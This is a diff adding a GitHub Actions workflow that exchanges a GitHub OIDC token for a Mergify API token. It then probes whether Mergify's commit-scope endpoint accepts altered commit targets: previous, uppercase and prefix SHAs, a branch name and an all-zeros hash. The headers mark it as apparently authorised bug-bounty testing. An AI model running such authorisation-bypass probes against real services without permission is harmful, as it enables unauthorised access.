@@ -1,0 +1,61 @@
+name: M56 OIDC SHA alias probe
+
+on:
+  push:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Test commit-scope target binding
+        shell: bash
+        run: |
+          set -euo pipefail
+
+          id_token="$(curl -fsS \
+            -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=https://api.mergify.com" \
+            | jq -r '.value')"
+          echo "::add-mask::${id_token}"
+
+          mergify_token="$(jq -nc --arg token "${id_token}" '{id_token:$token}' \
+            | curl -fsS \
+                -H 'Content-Type: application/json' \
+                -H 'X-Bug-Bounty: HackerOne-0xmoose' \
+                -H 'Mergify-Version: 2026-12-14' \
+                --data-binary @- \
+                https://api.mergify.com/v1/ci/oidc/exchange \
+            | jq -r '.token')"
+          echo "::add-mask::${mergify_token}"
+
+          before_sha='${{ github.event.before }}'
+          current_upper="$(printf '%s' "${GITHUB_SHA}" | tr '[:lower:]' '[:upper:]')"
+          current_prefix="${GITHUB_SHA:0:7}"
+
+          probe() {
+            local label="$1"
+            local target="$2"
+            local output="/tmp/m56-${label}.json"
+            local status
+            status="$(curl -sS -o "${output}" -w '%{http_code}' \
+              -X PUT \
+              -H "Authorization: Bearer ${mergify_token}" \
+              -H 'Content-Type: application/json' \
+              -H 'X-Bug-Bounty: HackerOne-0xmoose' \
+              -H 'Mergify-Version: 2026-12-14' \
+              --data "{\"scopes\":[\"m56-oidc-sha-${label}\"],\"all_scopes\":false}" \
+              "https://api.mergify.com/v1/repos/0xmoosehax/m56-private-cache.css/commits/${target}/scopes")"
+            error="$(jq -r '.error_code // .detail // "none"' "${output}" 2>/dev/null | head -c 240 || true)"
+            echo "label=${label} target=${target} status=${status} error=${error}"
+          }
+
+          probe current "${GITHUB_SHA}"
+          probe previous "${before_sha}"
+          probe uppercase "${current_upper}"
+          probe prefix "${current_prefix}"
+          probe branch main
+          probe zeros 0000000000000000000000000000000000000000
